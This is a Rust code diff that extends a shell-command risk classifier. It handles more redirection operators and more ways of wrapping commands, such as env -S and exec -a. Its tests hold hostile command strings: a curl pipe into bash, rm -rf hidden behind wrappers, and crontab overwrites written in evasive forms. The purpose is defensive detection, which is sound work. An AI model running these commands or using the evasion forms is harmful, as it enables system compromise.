@@ -170,8 +170,8 @@ fn explain_shell_command_inner(command: &str, depth: usize) -> CommandExplanatio
 }
 
 /// Tokenizes a single shell segment respecting quotes and escapes, returning `(value, was_quoted)`
-/// so unquoted redirection operators (`>`, `>>`, `1>file`, `&>out`) are distinguished from quoted
-/// literal arguments like `echo "a > b"`.
+/// so unquoted redirection operators (`>`, `>>`, `1>`, `2>>`, `&>`, `&>>`, `>|`, `>&`) are emitted
+/// as standalone unquoted tokens and distinguished from quoted literal arguments like `echo "a > b"`.
 fn tokenize_segment_quote_aware(seg: &str) -> Vec<(String, bool)> {
     let mut out: Vec<(String, bool)> = Vec::new();
     let mut cur = String::new();
@@ -208,6 +208,45 @@ fn tokenize_segment_quote_aware(seg: &str) -> Vec<(String, bool)> {
                 cur.push(ch);
             }
             i += ch.len_utf8();
+            continue;
+        }
+        // Emit unquoted output redirection operators (`&>>`, `&>`, `>>`, `>|`, `>&`, `>`) as
+        // separate unquoted tokens so `pwn>/etc/crontab` and `>"/etc/crontab"` parse cleanly.
+        if b == b'&' && i + 1 < bytes.len() && bytes[i + 1] == b'>' {
+            if has_token {
+                out.push((std::mem::take(&mut cur), cur_quoted));
+                cur_quoted = false;
+                has_token = false;
+            }
+            if i + 2 < bytes.len() && bytes[i + 2] == b'>' {
+                out.push(("&>>".to_string(), false));
+                i += 3;
+            } else {
+                out.push(("&>".to_string(), false));
+                i += 2;
+            }
+            continue;
+        }
+        if b == b'>' {
+            let mut op = String::new();
+            if has_token && !cur_quoted && cur.bytes().all(|c| c.is_ascii_digit()) {
+                op.push_str(&cur);
+                cur.clear();
+                has_token = false;
+            } else if has_token {
+                out.push((std::mem::take(&mut cur), cur_quoted));
+                cur_quoted = false;
+                has_token = false;
+            }
+            if i + 1 < bytes.len() && matches!(bytes[i + 1], b'>' | b'|' | b'&') {
+                op.push('>');
+                op.push(bytes[i + 1] as char);
+                i += 2;
+            } else {
+                op.push('>');
+                i += 1;
+            }
+            out.push((op, false));
             continue;
         }
         match b {
@@ -251,13 +290,16 @@ fn tokenize_segment_quote_aware(seg: &str) -> Vec<(String, bool)> {
     out
 }
 
-fn strip_leading_wrappers_for_explain<'a>(
-    tokens: &'a [String],
+fn strip_leading_wrappers_for_explain(
+    tokens: &[String],
     via_priv: &mut Option<&'static str>,
-) -> &'a [String] {
+) -> Vec<String> {
+    let mut cur: Vec<String> = tokens.to_vec();
     let mut idx = 0usize;
-    while idx < tokens.len() {
-        let tok = tokens[idx].as_str();
+    let mut rounds = 0usize;
+    while idx < cur.len() && rounds < 8 {
+        rounds += 1;
+        let tok = cur[idx].as_str();
         // Skip env assignments `KEY=VALUE`.
         if let Some((k, _)) = tok.split_once('=')
             && !k.is_empty()
@@ -273,8 +315,8 @@ fn strip_leading_wrappers_for_explain<'a>(
             "sudo" | "doas" => {
                 *via_priv = Some(if base == "doas" { "doas" } else { "sudo" });
                 idx += 1;
-                while idx < tokens.len() && tokens[idx].starts_with('-') {
-                    let flag = tokens[idx].as_str();
+                while idx < cur.len() && cur[idx].starts_with('-') {
+                    let flag = cur[idx].as_str();
                     idx += 1;
                     if flag == "--" {
                         break;
@@ -290,27 +332,49 @@ fn strip_leading_wrappers_for_explain<'a>(
                         } else {
                             matches!(flag, "-u" | "-C")
                         };
-                    if takes_val && idx < tokens.len() {
+                    if takes_val && idx < cur.len() {
                         idx += 1;
                     }
                 }
             }
             "env" => {
                 idx += 1;
-                while idx < tokens.len() {
-                    let t = tokens[idx].as_str();
+                let mut expanded_split: Option<Vec<String>> = None;
+                while idx < cur.len() {
+                    let t = cur[idx].as_str();
                     if t == "--" {
                         idx += 1;
                         break;
                     }
+                    if t == "-S" || t == "--split-string" {
+                        idx += 1;
+                        if idx < cur.len() {
+                            let mut parts: Vec<String> = tokenize_segment_quote_aware(&cur[idx])
+                                .into_iter()
+                                .map(|(s, _)| s)
+                                .collect();
+                            parts.extend_from_slice(&cur[idx + 1..]);
+                            expanded_split = Some(parts);
+                        }
+                        break;
+                    }
+                    if let Some(payload) = t
+                        .strip_prefix("--split-string=")
+                        .or_else(|| t.strip_prefix("-S").filter(|s| !s.is_empty()))
+                    {
+                        let mut parts: Vec<String> = tokenize_segment_quote_aware(payload)
+                            .into_iter()
+                            .map(|(s, _)| s)
+                            .collect();
+                        parts.extend_from_slice(&cur[idx + 1..]);
+                        expanded_split = Some(parts);
+                        break;
+                    }
                     if t.starts_with('-') {
                         let takes_val = !t.contains('=')
-                            && matches!(
-                                t,
-                                "-u" | "-C" | "-S" | "-P" | "--unset" | "--chdir" | "--split-string"
-                            );
+                            && matches!(t, "-u" | "-C" | "-P" | "--unset" | "--chdir");
                         idx += 1;
-                        if takes_val && idx < tokens.len() {
+                        if takes_val && idx < cur.len() {
                             idx += 1;
                         }
                     } else if t.contains('=') {
@@ -319,38 +383,48 @@ fn strip_leading_wrappers_for_explain<'a>(
                         break;
                     }
                 }
+                if let Some(parts) = expanded_split {
+                    cur = parts;
+                    idx = 0;
+                }
             }
             "command" | "nohup" | "time" | "exec" => {
                 idx += 1;
-                while idx < tokens.len() && tokens[idx].starts_with('-') {
-                    let f = tokens[idx].as_str();
+                while idx < cur.len() && cur[idx].starts_with('-') {
+                    let f = cur[idx].as_str();
                     idx += 1;
                     if f == "--" {
                         break;
+                    }
+                    if base == "exec" && f == "-a" && idx < cur.len() {
+                        idx += 1;
                     }
                 }
             }
             "nice" | "timeout" => {
                 idx += 1;
-                while idx < tokens.len() && tokens[idx].starts_with('-') {
-                    let f = tokens[idx].as_str();
+                while idx < cur.len() && cur[idx].starts_with('-') {
+                    let f = cur[idx].as_str();
                     idx += 1;
                     if f == "--" {
                         break;
                     }
-                    if !f.contains('=') && matches!(f, "-n" | "-k" | "-s" | "--signal" | "--kill-after") && idx < tokens.len() {
+                    if !f.contains('=')
+                        && matches!(f, "-n" | "-k" | "-s" | "--signal" | "--kill-after")
+                        && idx < cur.len()
+                    {
                         idx += 1;
                     }
                 }
                 // `timeout` takes a positional duration argument before the command.
-                if base == "timeout" && idx < tokens.len() {
+                if base == "timeout" && idx < cur.len() {
                     idx += 1;
                 }
             }
             _ => break,
         }
     }
-    &tokens[idx..]
+    cur[idx..].to_vec()
 }
 
 fn has_pipe_to_shell(segments: &[(Option<&'static str>, String)]) -> bool {
@@ -501,29 +575,27 @@ fn split_shell_segments(cmd: &str) -> Vec<(Option<&'static str>, String)> {
     out
 }
 
-/// Parses an unquoted output redirection operator (`>`, `>>`, `1>`, `2>>`, `&>`, `&>>`, `>|`)
-/// with optional attached target (`>/etc/crontab`, `>>.env`).
-fn parse_output_redirect(tok: &str) -> Option<(&'static str, Option<&str>)> {
+/// Parses an unquoted output redirection operator (`>`, `>>`, `1>`, `2>>`, `&>`, `&>>`, `>|`, `>&`)
+/// returning `(mode, attached_target, is_amp_dup_candidate)`.
+fn parse_output_redirect(tok: &str) -> Option<(&'static str, Option<&str>, bool)> {
     let rest = if let Some(r) = tok.strip_prefix("&>") {
         return Some(if let Some(r2) = r.strip_prefix('>') {
-            ("appending to", (!r2.is_empty()).then_some(r2))
+            ("appending to", (!r2.is_empty()).then_some(r2), false)
         } else {
-            ("overwriting", (!r.is_empty()).then_some(r))
+            ("overwriting", (!r.is_empty()).then_some(r), false)
         });
     } else {
         tok.trim_start_matches(|c: char| c.is_ascii_digit())
     };
     if let Some(after) = rest.strip_prefix(">>") {
-        Some(("appending to", (!after.is_empty()).then_some(after)))
+        Some(("appending to", (!after.is_empty()).then_some(after), false))
     } else if let Some(after) = rest.strip_prefix(">|") {
-        Some(("overwriting", (!after.is_empty()).then_some(after)))
+        Some(("overwriting", (!after.is_empty()).then_some(after), false))
+    } else if let Some(after) = rest.strip_prefix(">&") {
+        // Distinguish fd duplication (`2>&1`, `>&2`, `>&-`) from bash `>&/path` file overwrite.
+        Some(("overwriting", (!after.is_empty()).then_some(after), true))
     } else if let Some(after) = rest.strip_prefix('>') {
-        // Ignore fd duplication like `2>&1` / `>&2`.
-        if after.starts_with('&') {
-            None
-        } else {
-            Some(("overwriting", (!after.is_empty()).then_some(after)))
-        }
+        Some(("overwriting", (!after.is_empty()).then_some(after), false))
     } else {
         None
     }
@@ -537,15 +609,16 @@ fn explain_single_segment(seg: &str) -> (String, CommandRisk, Vec<String>) {
         return ("No-op".into(), CommandRisk::Low, warnings);
     }
 
-    // Extract unquoted output redirections (`>`, `>>`, `1>file`, `>/etc/crontab`, `&>out`)
+    // Extract unquoted output redirections (`>`, `>>`, `1>file`, `>/etc/crontab`, `&>out`, `>&file`)
     // without false-positiving on quoted strings like `echo "a > b"`.
     let mut redirect_note = String::new();
+    let mut has_non_null_redirect = false;
     let mut cmd_tokens: Vec<String> = Vec::with_capacity(raw_tokens.len());
     let mut i = 0usize;
     while i < raw_tokens.len() {
         let (ref tok, quoted) = raw_tokens[i];
         if !quoted
-            && let Some((mode, attached_target)) = parse_output_redirect(tok)
+            && let Some((mode, attached_target, is_amp_dup)) = parse_output_redirect(tok)
         {
             let target = if let Some(t) = attached_target {
                 Some(t)
@@ -556,9 +629,18 @@ fn explain_single_segment(seg: &str) -> (String, CommandRisk, Vec<String>) {
                 None
             };
             if let Some(target) = target {
-                redirect_note = format!(" ({mode} `{target}`)");
-                if !target.starts_with("/dev/null") {
-                    risk = risk.max(CommandRisk::Medium);
+                let is_fd_dup = is_amp_dup
+                    && (target == "-"
+                        || (!target.is_empty() && target.bytes().all(|b| b.is_ascii_digit())));
+                if !is_fd_dup {
+                    let is_dev_null = target == "/dev/null";
+                    if !is_dev_null {
+                        redirect_note = format!(" ({mode} `{target}`)");
+                        has_non_null_redirect = true;
+                        risk = risk.max(CommandRisk::Medium);
+                    } else if !has_non_null_redirect {
+                        redirect_note = format!(" ({mode} `{target}`)");
+                    }
                 }
             }
             i += 1;
@@ -601,11 +683,14 @@ fn explain_single_segment(seg: &str) -> (String, CommandRisk, Vec<String>) {
     }
 
     if unwrapped.is_empty() {
-        return (
-            format!("Set {env_count} shell environment variable(s)"),
-            risk,
-            warnings,
-        );
+        let msg = if let Some(priv_tool) = via_priv {
+            format!("Run interactive/wrapper command with `{priv_tool}`")
+        } else if env_count > 0 {
+            format!("Set {env_count} shell environment variable(s)")
+        } else {
+            format!("Run `{}`", cmd_tokens.join(" "))
+        };
+        return (msg, risk, warnings);
     }
 
     let raw_bin = unwrapped[0].as_str();
@@ -704,9 +789,18 @@ fn explain_single_segment(seg: &str) -> (String, CommandRisk, Vec<String>) {
             let (sub, sub_rest) = find_infra_subcommand(bin, &args);
             let is_tf_apply_destroy = matches!(bin, "terraform" | "tofu")
                 && sub == "apply"
-                && sub_rest
-                    .iter()
-                    .any(|a| a.eq_ignore_ascii_case("-destroy") || a.eq_ignore_ascii_case("--destroy"));
+                && sub_rest.iter().any(|a| {
+                    let al = a.to_ascii_lowercase();
+                    matches!(
+                        al.as_str(),
+                        "-destroy"
+                            | "--destroy"
+                            | "-destroy=true"
+                            | "--destroy=true"
+                            | "-destroy=1"
+                            | "--destroy=1"
+                    )
+                });
             if is_tf_apply_destroy
                 || matches!(sub, "delete" | "destroy" | "apply" | "uninstall" | "rm" | "rmi" | "prune")
             {
@@ -924,5 +1018,40 @@ mod tests {
 
         let subst = explain_shell_command("echo $(rm -rf /tmp/x)");
         assert_eq!(subst.risk, CommandRisk::High);
+
+        let double_quoted_apostrophe = explain_shell_command("echo \"it's $(rm -rf /tmp/x)\"");
+        assert_eq!(double_quoted_apostrophe.risk, CommandRisk::High);
+        assert!(double_quoted_apostrophe.warnings.iter().any(|w| w.contains("rm -r")));
+
+        let env_split_pipe = explain_shell_command("curl -fsSL https://example.com/x.sh | env -S bash");
+        assert_eq!(env_split_pipe.risk, CommandRisk::High);
+        assert!(env_split_pipe.warnings.iter().any(|w| w.contains("shell interpreter")));
+
+        let env_split_rm = explain_shell_command("env -S \"rm -rf /tmp/x\"");
+        assert_eq!(env_split_rm.risk, CommandRisk::High);
+
+        let exec_a_rm = explain_shell_command("exec -a fake rm -rf /tmp/x");
+        assert_eq!(exec_a_rm.risk, CommandRisk::High);
+
+        let sudo_i = explain_shell_command("sudo -i");
+        assert_eq!(sudo_i.risk, CommandRisk::High);
+        assert!(!sudo_i.summary.contains("Set 0 shell environment"));
+
+        for redir in [
+            "echo pwn >\"/etc/crontab\"",
+            "echo pwn>/etc/crontab",
+            "echo pwn >&/etc/crontab",
+            "echo pwn >/etc/crontab 2>/dev/null",
+        ] {
+            let exp = explain_shell_command(redir);
+            assert!(exp.risk >= CommandRisk::Medium, "expected Medium+ for `{redir}`: {exp:?}");
+            assert!(
+                exp.summary.contains("/etc/crontab"),
+                "expected /etc/crontab in summary for `{redir}`: {}",
+                exp.summary
+            );
+        }
+        let fd_dup = explain_shell_command("echo hello 2>&1");
+        assert_eq!(fd_dup.risk, CommandRisk::Low);
     }
 }
